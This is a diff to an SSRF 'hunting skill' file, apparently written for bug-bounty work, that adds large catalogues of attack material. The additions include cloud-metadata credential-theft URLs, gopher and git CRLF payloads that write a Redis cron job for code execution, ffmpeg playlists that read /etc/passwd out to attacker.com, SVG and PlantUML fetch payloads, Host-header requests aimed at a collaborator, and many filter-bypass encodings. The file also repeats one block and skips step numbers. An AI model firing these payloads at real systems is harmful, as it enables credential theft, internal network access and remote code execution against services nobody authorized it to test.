@@ -1,6 +1,6 @@
 ---
 name: hunt-ssrf
-description: Hunting skill for ssrf vulnerabilities. Built from 15 public bug bounty reports including AWS metadata SSRF (HackerOne $25k Analytics PDF, Shopify Exchange $25k, Capital One 106M-record breach, Dropbox/HelloSign $4,913), GCP metadata SSRF (Snapchat $4k), Azure IMDS SSRF (Azure DevOps $15k chain, ChatGPT Custom Actions MSRC), DNS rebinding SSRF (Concrete CMS, GitLab UrlBlocker), gopher-protocol-to-Redis-RCE (Yahoo Mail $15k), link-preview SSRF (Reddit Matrix $6k), and headless-browser PDF-generator SSRF chains. Use when hunting SSRF on any target — OOB Collaborator confirmation mandatory for blind cases.
+description: "Hunting skill for ssrf vulnerabilities. Built from 153 publicly-disclosed HackerOne SSRF reports (H1 #ID-only citations) spanning cloud-metadata SSRF (AWS IMDSv1, GCP v1/v1beta1, Azure IMDS, DO, Oracle, OpenStack), DNS rebinding (TOCTOU, CNAME-chain, resolution-failure disable), gopher/git:///ipfs:// protocol smuggling to Redis/SMTP/RCE, headless-browser PDF/screenshot chains, SVG/xlink-href and ffmpeg m3u8/concat payloads, webhook/oEmbed/Web-Push endpoint-registration sinks, and error-string/status-code/fault-code/cURL-code port-scan oracles. Use when hunting SSRF on any target — OOB Collaborator confirmation mandatory for blind cases."
 sources: github, hackerone_public, portswigger_research, binarysecurity_research
 ---
 
@@ -14,6 +14,10 @@ SSRF is highest-value when the target runs on cloud infrastructure (AWS, GCP, Az
 - **Link preview / URL fetching features** — Reddit-style preview APIs, Slack-style unfurling, media processors
 - **Dataset/file import pipelines** — anything that fetches remote URLs on behalf of a user
 - **Enterprise self-hosted software** (GitHub Enterprise, GitLab) — SSRF frequently chains to RCE via internal services
+- **Kubernetes control-plane manifest URL fields** — StorageClass `provisioner`/`resturl`, `ValidatingWebhookConfiguration.clientConfig.url`, aggregated extension servers, admission webhooks: apiserver fetches the URL you supply (#776017, #941178)
+- **Diagram / media / document renderers** — PlantUML `!include`, mermaid links, video-to-GIF converters (imgur `/vidgif`), PDF/template renderers, image-classification ML endpoints: they fetch URLs server-side as a side effect of "processing" (#689245, #247680, #265050, #409701, #206894)
+- **Local developer tooling bound to localhost** — MCP/dev servers, headless-Chrome remote-debugging ports (9222), SQLite-engine agents: DNS-rebindable, no Origin check; turn a browsing victim into an SSRF proxy into their LAN + steal request history (#3176157, #781295)
+- **Web Push / notification endpoint registration** — subscribe an arbitrary `endpoint` URL, the server POSTs to it blindly (#3608558, #411865)
 
 Payouts are highest when SSRF reaches: cloud credentials → account takeover, internal admin APIs → data exfil, or chains to RCE.
 
@@ -100,6 +104,23 @@ OOB means: a Burp Collaborator domain, an `interactsh-client` listener, `openswa
 ?home=
 ?st=
 ?aspxerrorpath=
+?source=                (dual-param video-upload sinks: /upload, /vidgif)
+?players=               (Lichess game-export — semantically masked URL param, reads source)
+?image_host=            (image resize/proxy)
+?consumerUri=           (OAuth icon-URI fetchers, Jira CVE-2017-9506)
+?q=                     (web_resource/url-info proxies, Infogram)
+?masterUrl=             (Solr ReplicationHandler, CVE-2021-27905)
+?request_uri=          (OIDC/OAuth, CVE-2020-10770)
+?bzIframeUrl=          (SSO/login-widget iframe fetch)
+?address= / ?company=   (checkout/billing form fields treated as URLs)
+?u=                    (WordPress press-this.php scrape)
+?operator=             (WebLogic UDDI, CVE-2014-4241)
+?consumerUri=          (Jira OAuth icon URI)
+?ip=                   (rompager.php style curl host sink)
+?resturl=              (Kubernetes StorageClass)
+?import_url=          (git imports)
+?remote_image_url/source/src= (nested-image params)
+?filename=            (Sentry/stacktrace / HLS source)
 ```
 
 ### JS Patterns (in client-side code)
@@ -121,13 +142,37 @@ Via: 1.1 internal-proxy
 X-Cache headers revealing internal hostnames
 ```
 
+### Response Header Signals
+```
+X-Forwarded-For headers echoed back
+Server: internal-service
+Via: 1.1 internal-proxy
+X-Cache headers revealing internal hostnames
+```
+
 ### Tech Stack Signals
-- **Kubernetes** — any public-facing aggregated API, metrics endpoints
-- **GCP** — any service fetching URLs that runs on Compute Engine/GKE
-- **Node.js/Python** with URL-fetching libraries (`requests`, `node-fetch`, `axios`)
-- **Headless browsers** (headed browser) used for screenshots/PDF — extremely high value
-- **XML/DSPL/CSV import features** — XXE-style SSRF vector
-- **OAuth/webhook registration** endpoints
+- **Kubernetes** — any public-facing aggregated API, metrics endpoints, StorageClass/admission-webhook URL fields (#776017, #941178)
+- **GCP** — any service fetching URLs that runs on Compute Engine/GKE; check `computeMetadata/v1beta1/` (no `Metadata-Flavor` header needed)
+- **Node.js/Python** with URL-fetching libraries (`requests`, `node-fetch`, `axios`, `undici`) — test for parser-divergence and redirect-following bugs (#1663788, #2429894)
+- **libcurl/curl backends** — test codepage Best-Fit conversion, IPv6 zone stripping, zero-padded IPv4-mapped IPv6 (#2552179, #2814750, #2493548); enumerate enabled protocol wrappers first (`file:// dict:// gopher:// ftp:// sftp:// scp:// tftp:// pop3:// imap:// smtp://`)
+- **Headless browsers** (PDF/screenshots) — extremely high value
+- **XML/SVG/DSPL/CSV parsers** — XXE-style and `xlink:href`/`fill=url()` SSRF vector (#409701, #265050, #742808)
+- **OAuth/webhook/Web-Push registration** endpoints
+- **ffmpeg/Lavf image-video processors** — m3u8 HLS + `concat:`/`subfile:` protocols (#115857, #115978)
+- **Sentry / crash-report ingestion** — fetches stackframe `filename` server-side (#374737)
+
+### Non-URL-Parameter SSRF Surfaces (hunt these, not just `?url=`)
+SSRF doesn't always arrive through a URL param. The corpus proves these surface classes fetch attacker-supplied destinations:
+
+- **Host:port config fields** — any settings panel that dials out on submit: Jabber/XMPP server+port (#1018568), SMTP/IMAP/Sieve host+port in mail apps (#1736390, #1741525, #1746582), webhook URL, Web Push endpoint, notification subscription endpoint (#3608558, #411865). Enumerate **every** host+port pair a product accepts — each is an independent SSRF sink even after others are patched. **Dialect:** if the field has an `sslMode`/`encryption` toggle, set it to `"none"` so non-TLS ports aren't killed by a handshake mismatch (#1736390).
+- **File import / remote-download** — "import from URL", remote attachment URLs, "Add remote files" file-replace, carrierwave `remote_*_url` seed attributes (#826361), repo/picture/schema import-from-URL (#191216).
+- **Diagram / media render directives** — ffmpeg m3u8 HLS segments, PlantUML `!include`, SVG `fill="url(...)"` / `<image xlink:href>`, video/GIF converters (#689245, #265050, #409701, #247680, #237381, #91816).
+- **HTML/XML/SVG file upload rendered server-side** — upload a file whose content is XML/SVG/HTML, server parses/render it and fetches references (#409701, #742808, #746541).
+- **Error-reporting / crash-report pipelines** — Sentry-style store endpoint fetches the `filename` of each stack frame (source scraping) server-side (#374737).
+- **OAuth/SSO validation endpoints** — validating a mail/OAuth account (`validateOffice365Account`, GWT-RPC `UtilityService`, account "test" buttons) must connect to a user-supplied server (#16571, #446593).
+- **Redirect service chaining** — the fetch function isn't a param; the *redirect target* is (Discourse image → 302 → gopher/ftp, tinyurl → internal). See Redirect-Based SSRF.
+- **Request headers that select destination** — a proxy/analytics layer may use a header to pick the backend. Beyond `Referer`, test `X-BEResource`, `X-AnonResource-Backend` (Exchange CVE-2021-26855 #1119224), `X-ProxyUser-Auth-Token`, and arbitrary `x-*` headers that the server trusts for backend routing.
+- **Host-header manipulation** — if the server builds an outbound URL or backend route from the incoming `Host` header, forging `Host` makes it connect anywhere (#398799).
 
 ---
 
@@ -150,12 +195,13 @@ X-Cache headers revealing internal hostnames
    ```
    Confirm the server makes an outbound connection. This proves execution before attempting internal targets.
 
-4. **Test internal cloud metadata endpoints**:
+6. **Test internal cloud metadata endpoints**:
    - GCP: `http://metadata.google.internal/computeMetadata/v1/`
    - AWS: `http://169.254.169.254/latest/meta-data/`
    - Azure: `http://169.254.169.254/metadata/instance`
+   - OpenStack: `http://169.254.169.254/meta-data/` — often missed, add it to the rotation (#128685)
 
-5. **Test localhost and common internal ports**:
+7. **Test localhost and common internal ports**:
    ```
    http://localhost/
    http://127.0.0.1:8080/
@@ -164,24 +210,39 @@ X-Cache headers revealing internal hostnames
    http://127.0.0.1:9090/  (Prometheus)
    http://127.0.0.1:9200/  (Elasticsearch)
    ```
+   For Kubernetes, also try the cluster-internal service DNS `https://kubernetes.default.svc/` — reachable even when GCP metadata (HTTP) is unreachable on a HTTPS-only path (#1115139).
 
-6. **Check for redirect-based SSRF** — if the endpoint validates the initial URL but follows 30x redirects, host a redirect server pointing to internal addresses. Kubernetes report (Report 3) was specifically triggered by hijacked API servers returning 30x responses.
+8. **Check for redirect-based SSRF** — if the endpoint validates the initial URL but follows 30x redirects, host a redirect server pointing to internal addresses. Kubernetes report (Report 3) was specifically triggered by hijacked API servers returning 30x responses. Dialect tips from corpus:
+   - Redirect can **change the scheme** to a non-HTTP wrapper: `Location: gopher://...`, `ftp://...`, `git://...` (#228377, #115748, #2301565).
+   - Redirect can **carry userinfo** that becomes an internal `Authorization: Basic` header (#187520, #204513).
+   - Some filters block 301/302 but follow **303 See Other** — test all three (#508459).
+   - The validator may check only the **initial host**, never the redirect destination or the post-DNS IP.
 
-7. **Test JavaScript-execution contexts** (headless browsers, PDF renderers):
-   - Inject `<script>` tags that make `XMLHttpRequest` or `fetch()` calls to internal services
-   - Exfil via DNS: encode response data in subdomain of your callback domain
+9. **Test JavaScript-execution contexts** (headless browsers, PDF renderers):
+   - Inject `<script>` tags that make `XMLHttpRequest` or `fetch()` calls to internal services, or `<iframe src=...>` — if the iframe is filtered, wrap it: `<svg><style><h1/><iframe src="...">` (#1115139).
+   - Exfil via DNS: encode response data in subdomain of your callback domain.
+   - Use `window.location=` (not iframes) for sinks blocked by `X-Frame-Options` (#341876).
+   - Headless/PDF sinks sometimes skip `text/plain` responses — force `application/json` with `?alt=json` (#341876).
 
-8. **Enumerate the internal network** using timing differences and error message variations:
-   - Port scan via response time (`connection refused` vs timeout)
-   - Check error messages for hostname/IP leakage
+10. **Enumerate the internal network** using oracle differentiation, not just timing:
+    - Time-based: closed `<100ms`, open `>1000-5000ms` (#1736390)
+    - Error-string difference (see Oracle catalog below)
+    - HTTP status difference (open 500 / closed 422, open 200 / closed 404)
+    - Response body length (open `>3000 bytes`, closed short)
+    - `Content-Length: 0` (closed) vs nonzero (open)
+    - cURL error-code differential: open non-HTTP `CURLE_RECV_ERROR`(56), refused `CURLE_COULDNT_CONNECT`(7), filtered/timeout `CURLE_OPERATION_TIMEDOUT`(28) (#50537)
+    - XML-RPC/oEmbed fault codes (e.g. `faultCode 17` reachable vs `16` unreachable) (#406387)
+    - Port-scan targets that echo banners in "wrong status line" errors (#158016)
 
-9. **Chain findings** — if you have SSRF to internal services, look for:
-   - Unauthenticated admin endpoints
-   - Redis, memcached (protocol smuggling)
-   - Internal OAuth token endpoints
-   - SSRF → CSRF → RCE (GitHub Enterprise pattern)
+11. **Trigger the operation twice / re-run the job** — one-time-per-invocation SSRF defenses often don't apply on the second run (#369451), or the first fetch only happens past a one-time guard.
 
-10. **Document the full chain** with screenshots of each hop before reporting.
+12. **Chain findings** — if you have SSRF to internal services, look for:
+    - Unauthenticated admin endpoints
+    - Redis, memcached (protocol smuggling via gopher://, `git://`, CRLF)
+    - Internal OAuth token endpoints (Jolokia `jvmtiAgentLoad` JMX → JVM agent → RCE #1547877)
+    - SSRF → CSRF → RCE (GitHub Enterprise pattern)
+
+13. **Document the full chain** with screenshots of each hop before reporting.
 
 ---
 
@@ -215,9 +276,20 @@ http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/def
 http://169.254.169.254/computeMetadata/v1/project/project-id
 http://metadata/computeMetadata/v1/
 
+# GCP v1beta1 - does NOT require Metadata-Flavor header (direct bypass) (#341876)
+http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token
+http://metadata.google.internal/computeMetadata/v1beta1/instance/attributes/?recursive=true&alt=json
+# ?alt=json forces application/json so headless/PDF sinks that skip text/plain still render it
+# ?recursive=true dumps ALL instance attributes incl. kube-env (Kubelet CA+key) -> container RCE
+# v1beta1 header variant: X-Google-Metadata-Request: True (#530974)
+
 # Azure IMDS
 http://169.254.169.254/metadata/instance?api-version=2021-02-01
 http://169.254.169.254/metadata/instance/network/interface/0/ipv4/ipAddress/0/publicIpAddress?api-version=2017-04-02&format=text
+
+# OpenStack - often missed, include it (#128685)
+http://169.254.169.254/meta-data/
+http://169.254.169.254/latest/meta-data/
 
 # DigitalOcean
 http://169.254.169.254/metadata/v1.json
@@ -264,6 +336,51 @@ EOF
 # Watch COLLABORATOR for callbacks from the ffmpeg process
 ```
 
+### ffmpeg `concat:` / `subfile:` — SSRF → LFI (read server files) (#115857, #115978)
+
+ffmpeg/Lavf can read **local files** through the `concat:` and `subfile:` demuxers. A playlist segment that mixes `concat:` + `file://` reads the file off disk, not over the network.
+
+```bash
+# concat:URL|file:///etc/passwd — Lavf GETs the file content as the "next stream" (#115857)
+cat > /tmp/lfi.m3u8 << 'EOF'
+#EXTM3U
+#EXTINF:10.0,
+concat:http://attacker.com/header.m3u8|file:///etc/passwd
+#EXT-X-ENDLIST
+EOF
+
+# Blind file-existence oracle (#115978):
+# concat:file:///etc/passwd|http://attacker/  -> attacker gets a hit ONLY if the file exists
+# Serve it with Content-type: video/avi + Content-Length set to pass "is this a video" checks
+```
+
+Carrier variant: a `.avi` with a **GAB2 (subtitle) chunk** referencing the m3u8 auto-fires the playlist on upload, no URL-fetch feature needed (#237381).
+
+### SVG paint-server / xlink:href SSRF (#265050, #409701)
+
+SVG vector rasterization resolves URL references server-side. No scripting required.
+
+```xml
+<!-- paint-server: rasterizer fetches the URL and renders remote data into output (#265050) -->
+<svg><path fill="url(https://attacker.com/x.svg#fragment)" stroke="#a1a1a1"/></svg>
+
+<!-- xlink:href image fetch, works even when filename is .png if Content-Type: image/svg+xml (#409701) -->
+<svg xmlns="http://www.w3.org/2000/svg"><image xlink:href="http://169.254.169.254/latest/meta-data/"/></svg>
+```
+
+Only `http://` and `ftp://` typically produce interaction (no https/gopher); `xlink:href` also enables local-file reads and the Imagetragic/billion-laughs family. File-existence oracle: reference a known local image path + a remote callback — if the local one exists, the remote fetch fires (#223203).
+
+### Diagram renderers (PlantUML, mermaid) (#689245)
+```text
+@startuml
+start
+    :Do some stuff;
+    !include http://169.254.169.254/latest/meta-data/
+stop;
+@enduml
+```
+PlantUML `!include <url>` makes the renderer fetch the URL server-side; diagrams are usually served at `/png/<base64-encoded-uml>`.
+
 ### Redirect-Based SSRF (when direct is blocked)
 ```python
 # Simple Python redirect server
@@ -277,6 +394,13 @@ class Redirect(BaseHTTPRequestHandler):
 
 HTTPServer(('0.0.0.0', 8080), Redirect).serve_forever()
 ```
+
+Redirect dialect tips (corpus-proven):
+- **Scheme-change redirects** — `Location: gopher://...` / `ftp://...` / `git://...` reach non-HTTP protocols past an http-only filter (#228377, #115748).
+- **Auth-smuggling redirects** — `Location: http://user:pass@192.168.0.1:port/` makes the server attach `Authorization: Basic ...` to requests to internal hosts (#187520, #204513).
+- **303-only bypass** — some webhook policies block 301/302 but follow 303 to metadata (#508459).
+- **IPv4-mapped-IPv6 redirect target** — `Location: http://[::ffff:a9fe:a9fe]/` is the compressed form of 169.254.169.254, missed by naive IPv4 filters (#2301565).
+- **Trailing `?` / `#`** on the redirect target so the backend's appended path (`/statements`, `/volumes`) lands harmlessly and the metadata root answers (#1628102, #776017).
 
 ### JavaScript-Based SSRF (headless browser contexts)
 ```javascript
@@ -296,6 +420,57 @@ x.onload = function(){
   img.src = 'https://'+btoa(x.responseText.substring(0,50))+'.COLLABORATOR';
 }
 ```
+
+### Blind / Port-Scan Oracle Catalog (confirm open vs closed without content)
+Where an endpoint hides the response, use the *variation* it leaks per target to map the internal network:
+
+- **Error-string difference** — distinct messages for open vs closed vs banner:
+  - Closed: `Unable to connect to 127.0.0.1:1 (Connection refused)` vs open-HTTP: `Unknown mime-type: text/html` vs open-non-HTTP: `A valid response status line was not found` (#243865)
+  - Open: `Download failed` vs closed: `Invalid data source` (#280511)
+  - Open webhook: `Hook executed successfully but returned HTTP 404 ...nginx...` (leaks banner) vs closed: `Hook execution failed: Failed to open TCP connection ... (Connection refused)` (#301924)
+  - cURL codes: `CURLE_RECV_ERROR`(56) open · `CURLE_COULDNT_CONNECT`(7) closed · `CURLE_OPERATION_TIMEDOUT`(28) filtered (#50537)
+  - XML-RPC faultCodes: `17` = target URI reachable, `16` = unreachable (#406387)
+- **Status code** — open port returns an HTTP 500/200, closed a 422/404 (#67389); open non-HTTP port crashed fetch with `ChannelClosed`, closed with a generic message, HTTP port with `Page fetched successfully` (#178184).
+- **Response length** — open returns a body `>3000 bytes`, closed short (#2015554); `Content-Length: 0` = closed, nonzero = open (#738553).
+- **Timing** — closed `<100ms`, open `>1000-5000ms` (#1736390); keep SSL mode "none" so non-TLS ports don't die on the TLS handshake.
+- **Error-body reflection** — a fetch failure that embeds the whole upstream response (headers + body) lets you fingerprint internal services without a real read (`.8080` Couchbase only visible in view-source) (#1691501, #358119).
+- **Banner-in-error** — `wrong status line: "SSH-2.0-OpenSSH_6.6.1p1"` reflects the remote service banner, turning SSRF into a banner scanner (#158016).
+- **First-byte response leak** — only the first character of an internal response appears in the app's error log (#809248); klog verbosity=10 dumps the full body into `kube-apiserver.INFO` (#941178).
+- **Response-body option output** — a fetch-into-file + downloadable feature turns blind SSRF into full read-back (#1364797, #1595006).
+
+These gather where timing flutters; pick whichever the target leaks and standardize on it.
+
+### Binary / text protocol smuggling (gopher, git, SMTP, Redis)
+When a filter blocks http(s) or you want RCE, move to non-HTTP schemes:
+```bash
+# gopher -> Redis (write via cron), classic #441090 / Yahoo-Mail variant
+gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall...SET stuff /var/spool/cron/root...BGSAVE
+
+# git:// CRLF injection into raw Redis socket (#441090) - poison a resque/system_hook queue -> class_eval RCE
+git://127.0.0.1:6379/\n multi\n sadd resque:gitlab:queues system_hook_push\n ...\n exec
+
+# gopher -> SMTP :25 (send mail) (#895696)
+GET /some/url-function/http%3A%2F%2F127.0.0.1%3A25  # or via a redirect to gopher
+
+# tftp:// UDP packet injection (memcache/redis-udp) + ftp:// TARPIT resource-exhaustion DoS (#115748)
+tftp://evil.com:12346/TESTUDPPACKET
+```
+
+### ipfs:// scheme-handler traversal SSRF (#3366484)
+Custom URL-scheme handlers that percent-decode the host/CID and splice it into a gateway path are amenable to path traversal:
+```
+ipfs://..%2F..%2Fapi/v0/shutdown     # escapes the /ipfs/ sandbox -> local gateway admin API
+ipfs://..%2F..%2Fapi/v0/id
+```
+Same family: `CURLU_URLDECODE` without normalization, encoded separators (`%2F`) in scheme handlers.
+
+### Host-header `userinfo@` SSRF via forward proxy (#310036)
+Some forward proxies split `userinfo@host` in the `Host` header and connect to the attacker host — no URL param needed:
+```
+GET / HTTP/1.1
+Host: www.target.com:80@COLLABORATOR.burpcollaborator.net
+```
+Leaks internal IP, Auth, cookies, and `X-BlueCoat-Via` trace headers to the attacker host.
 
 ### Grep Patterns for Source Code Review
 ```bash
@@ -334,6 +509,26 @@ ffuf -w $HOME/openswarm/wordlists/dirbust/params.txt \
 
 7. **IMDSv1 still enabled** — Cloud deployments that haven't migrated to IMDSv2 (AWS) or haven't required the `Metadata-Flavor` header (GCP) allow unauthenticated credential access from any SSRF.
 
+8. **Hostname-only validation, IP never checked** — The app string-matches the *hostname* against blocklists but never validates the IP returned by DNS resolution. Attacker registers a free dynamic-DNS domain pointing at a private IP → one DNS lookup, no rebinding race needed (#3393664).
+
+9. **Resolver returns empty → vacuous pass** — `Resolv.getaddresses` (Ruby) returns `[]` for certain encoded hostnames, so `ips.any? { private? }` passes trivially (`any?` on empty = false). libc-dependent, so test the target's OS (#287245).
+
+10. **Filter-range blind spots** — PHP `FILTER_FLAG_NO_PRIV_RANGE`/`NO_RES_RANGE` don't cover GCP `metadata.google.internal`, Alibaba `100.100.100.200`, `.local`/`.localhost` suffixes; `0.0.0.0` and `169.254.0.0/16` missing from many blocklists (#1608039, #925527).
+
+11. **Third-party allowlist pivot** — allowlisting a whole external domain (`*.fogbugz.com`) lets an attacker chain a subdomain takeover / request-smuggling / cache-poisoning bug on that trusted domain into arbitrary URL fetch by the target's `Kernel.Open`/curl (#1092230).
+
+12. **Client-library parser divergence** — the *outbound client* (curl, libuv, whatwg-url, undici) parses URLs/IPs differently than the validator: libcurl codepage Best-Fit conversion (#2552179), IPv6 zone stripping (#2814750), zero-padded IPv4-mapped-v6 (#2493548), libuv IDNA/punycode (#2429894), undici redirect-following to non-http schemes (#1663788), whatwg-url-vs-curl backslash host split (#704621).
+
+13. **Redirect destination never re-validated, and redirects can change scheme** — client follows 30x into `gopher://`/`ftp://`/`git://` or to internal hosts; policy checks only the initial URL (#228377, #115748, #187520, #508459).
+
+14. **DNS rebinding protection disabled on resolution failure** — a DNS lookup error on the first try skips the rebinding defense entirely; CNAME chains defeat cache pinning (#632101); low-TTL + re-run (#369451) similarly slip first-run guards.
+
+15. **Path/extension/allowlist check on the wrong component** — a URL-decoded path param (`/avatar/:hash`), a query-string-stuffed allowlist domain (`?q=http://yimg.com/`), multi-`@` userinfo stuffing, `%0A` LF injection, or a `#` fragment that survives can all satisfy a naive `str.contains(allowlist)` check while the real host is internal (#878779, #398641, #643622, #514224).
+
+16. **SSRF via config/flag injection** — a URL-derived string is spliced into a config or CLI flag: git `-c http.<url>.proxy` from `import_url` (#855276), Solr `masterUrl` replication (#1183472), `ShopifyAPI port: @host` re-parse (#423437).
+
+17. **Windows UNC path resolution** — Apache on Windows resolves `\\host\share` request paths, connecting to attacker hosts and leaking NTLM hashes (#2585385, #2612028).
+
 ---
 
 ## Bypass Techniques
@@ -347,6 +542,10 @@ http://[::ffff:127.0.0.1]/
 http://[::ffff:169.254.169.254]/
 http://0000::1:80/
 http://[0:0:0:0:0:ffff:127.0.0.1]/
+http://[::]/                    (bare IPv6 any/unspecified — reaches all-interface services, #61312)
+http://[64:ff9b:1::7f00:1]:port/  (NAT64 local-use prefix /48, #3634400 — vs well-known /96)
+http://[::ffff:0127.000.0.1]/   (octal/zero-padded IPv4 inside IPv4-mapped-v6, #2493548)
+http://[fe80::1%25eth0]/        (IPv6 zone-id stripping, libcurl drops %eth0, #2814750)
 
 # Decimal/octal/hex encoding of IP
 http://2130706433/          (127.0.0.1 decimal)
@@ -356,19 +555,26 @@ http://127.1/               (short form)
 http://127.0.1/             (short form variant)
 http://0/                   (resolves to 0.0.0.0)
 http://2852039166/          (169.254.169.254 decimal)
+http://0177.1/              (octal short form, #215105)
+http://0x7f.1/              (hex dotted short form, #128685, #215105)
+http://0.0.0.0/             (connects to 127.0.0.1; missing from many blocklists, #925527)
+http://169.254.0.0/16       (metadata link-local range gap, #925527)
 
 # DNS rebinding — register a domain that resolves to internal IP after first check
 # Use https://lock.cmpxchg8b.com/rebinder.html
+# 0-TTL + CNAME chains defeat cache pinning (#632101); wildcard A .*.local.domain -> 0.0.0.0 (#925527)
 
 # Subdomain pointing to internal IP
 http://localtest.me/         (resolves to 127.0.0.1)
 http://127.0.0.1.nip.io/
 http://customer.attacker.com/ (A record → 192.168.1.1)
+*.servegame.com / no-ip.com    (dynamic DNS → private IP, no rebinding race, #3393664)
 
 # CIDR / rare address variants
 http://127.127.127.127/
 http://127.0.0.0/
 http://127.0.1.3/
+http://127.0.0.x/            (filter blocked only exact 127.0.0.1, #879803)
 
 # URL parser confusion
 http://evil.com@127.0.0.1/
@@ -378,35 +584,45 @@ http://evil.com\.127.0.0.1/   (backslash)
 http://127.1.1.1:80\@127.2.2.2:80/    (weak parser)
 http://127.1.1.1:80#\@127.2.2.2:80/   (weak parser)
 0://evil.com:80;http://google.com:80/ (filter_var() bypass)
+http://169.254.169.254\@allowed.com   (backslash-before-@: validator vs client parse differently, #1747596)
 
 # Enclosed alphanumerics / bubble text bypass
 http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ  (= example.com)
+http://⑯⑨。②⑤④。⑯⑨｡②⑤④  (= 169.254.169.254, fullwidth dots; bypasses FILTER_VALIDATE_IP, #1702864)
+http://¹²7.0.0.1              (curl Best-Fit codepage conversion on CJK-locale systems, #2552179)
 
 # Malformed URL bypass
 localhost:+11211aaa
 localhost:00011211aaaa
 
+# Allowlist-substring bypasses (str.contains(domain) check)
+http://127.0.0.1:6868/status/?q=http://allowed.com/    (stuff allowlist into query string, #398641)
+https://1:@127.0.0.1:\@@@@w.allowed.com/@https://allowed.com/   (multi-@ userinfo stuffing, #643622)
+/help_docs?url=http://127.0.0.1:22/?%0Ahttps://allowed.com/    (LF %0A line-injection, #514224)
+
 # Protocol confusion
 file:///etc/passwd
 dict://127.0.0.1:6379/
 gopher://127.0.0.1:6379/_FLUSHALL  (Redis via gopher)
+git://127.0.0.1:6379/CRLF...       (git:// scheme + CRLF -> Redis commands, #441090)
+ipfs://..%2F..%2Fapi/v0/shutdown   (scheme-handler path traversal -> gateway admin, #3366484)
 ftp://127.0.0.1/
 tftp://evil.com:1337/test
 sftp://attacker.com:11111/
 ldap://127.0.0.1/
+```
 
-# Redirect chain bypass
-https://allowlisted-domain.com → HTTP 301 → http://169.254.169.254/
+### Header-driven SSRF (no URL param)
+```
+# Host-header controls outbound target (#398799)
+curl -X POST -H 'Host: 162.243.147.21:81' 'https://target/-/jira/login/oauth/access_token'
 
-# Case variation / URL encoding
-http://Localhost/
-http://127.0.0.1%2F@evil.com/
-http://127.0.0.1/%61dmin
-http://127.0.0.1/%2561dmin
+# Forward proxy splits userinfo@host in Host header -> connect to attacker (#310036)
+GET / HTTP/1.1
+Host: www.target.com:80@COLLAB.burpcollaborator.net
 
-# Combined URL parser trick (different libraries parse differently)
-http://1.1.1.1 &@2.2.2.2# @3.3.3.3/
-# urllib → 1.1.1.1, requests → 2.2.2.2, urllib → 3.3.3.3
+# Backend-selection headers (Exchange CVE-2021-26855, #1119224)
+X-AnonResource=true; X-AnonResource-Backend=COLLAB/ecp/default.flt?~3; X-BEResource=localhost/owa/auth/logon.aspx?~3
 ```
 
 ### Schema/Protocol Bypasses
@@ -419,12 +635,26 @@ http://169.254.169.254:80@evil.com/
 ### TOCTOU (Time-of-Check vs Time-of-Use)
 - Validate URL → sleep → redirect to internal (race condition with DNS rebinding)
 - Register a domain with 0-TTL, rotate DNS between validation and fetch calls
+- DNS-resolution failure on the *first* lookup can skip the rebinding defense entirely (#632101)
+- Re-running the job/operation the 2nd time may skip one-time guards (#369451)
+
+### Two-stage (discovery) SSRF — oEmbed/second fetch (#793704)
+Some endpoints fetch your URL, then parse its response for a **second** URL to re-fetch with no validation. If the app looks for `<link rel="alternate" type="application/json+oembed" href="...">`, point it at a page you control that returns a metadata/internal href:
+```html
+<!DOCTYPE html><html><head>
+<link rel="alternate" type="application/json+oembed" href="http://169.254.169.254/metadata/v1.json"/>
+</head><body></body></html>
+```
+Then call the oEmbed endpoint with your page as `url`. The app fetches hop 2 server-side to your metadata target.
 
 ### When Response is Not Returned (Blind SSRF)
 - Use DNS-only callbacks (data encoded in subdomain labels)
 - Use timing differences for port scanning
 - Use different HTTP methods (PUT/DELETE) to trigger distinct behaviors on internal services
 - Chain with other bugs that leak response data (e.g., error messages, logs)
+- If the app emails/webhooks you on fetch *failure*, the **absence** of the failure notice is an open-port oracle (#243277)
+- Fetch-into-file + downloadable output turns blind SSRF into full read-back (#1364797, #1595006)
+- Headless-context: query the Chrome DevTools remote-debugging port (`localhost:9222/json`) to dump every open tab (#781295); use iframe `onload` + `a.click()` reload count as an open/closed port signal (#783392)
 
 ---
 
@@ -459,47 +689,162 @@ A public-facing "link preview" API accepted a `url` parameter and fetched the ta
 ### Scenario B: Kubernetes API Compromise via Hijacked Aggregated Server (Kubernetes Pattern)
 An attacker who could register a Kubernetes API extension server (metrics-server equivalent) returned `302 Location: http://127.0.0.1:6443/api/v1/secrets` responses to the aggregation layer. Because the aggregation proxy followed redirects automatically without re-validating the destination against the internal network blocklist, the redirect caused the aggregation layer itself (running with elevated cluster credentials) to fetch internal Kubernetes API secrets and return them in the response. This effectively allowed an attacker with limited API registration privileges to escalate to full cluster secret read access — a critical privilege escalation via SSRF chained through trusted infrastructure components.
 
+### Scenario C: Kubernetes StorageClass `resturl` → half-blind SSRF → leaked response (Kubernetes Pattern, corpus #776017)
+A managed-Kubernetes user could create a `StorageClass` whose `provisioner` was glusterfs and set `resturl: "http://attacker:6666/#"`. The `#` fragment stripped the `/volumes` path the client appended, landing the request on the attacker host; a 302 there converted the fetch's POST into a GET (Go net/http behavior) so internal targets like `http://169.254.169.254/` received a GET. The aborted JSON responses leaked back through `kubectl describe pvc`/`kubectl get event`, and on Go < 1.12 a CRLF sequence in `resturl` smuggled a second HTTP request into kube-controller-manager's logs. This is a clean example of a **half-blind** SSRF where the impact (metadata access, request smuggling) is real even though the response isn't returned inline — recovered through orchestration-tool verbosity.
+
+### Scenario D: Headless Renderer → GCP v1beta1, no header, kube-env → container RCE (#341876)
+A screenshot service rendered user-supplied templates. Because the renderer ran on GKE with IMDSv2-equivalent protection missing, the attacker used `window.location="http://metadata.google.internal/computeMetadata/v1beta1/instance/attributes/?recursive=true&alt=json"`. The v1beta1 API needed **no `X-Google-Metadata-Request` header**, and `?alt=json` produced an `application/json` body that the screenshot sink rendered back. The recursive dump included `kube-env` (the Kubelet CA + client key), which let the attacker issue a `kubectl` against the cluster, `exec` into any pod, and read the service-account token from `/var/run/secrets/kubernetes.io/serviceaccount/token` — full container escape and cluster compromise.
+
 ---
 
-## Disclosed Report Citations (Backfill +6 — 2018-2024)
+## Disclosed Report Citations
 
-The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Cloud-metadata SSRFs across all three providers, DNS rebinding, gopher-to-Redis-RCE, link-preview SSRF, and headless-browser/PDF-generator chains are all represented.
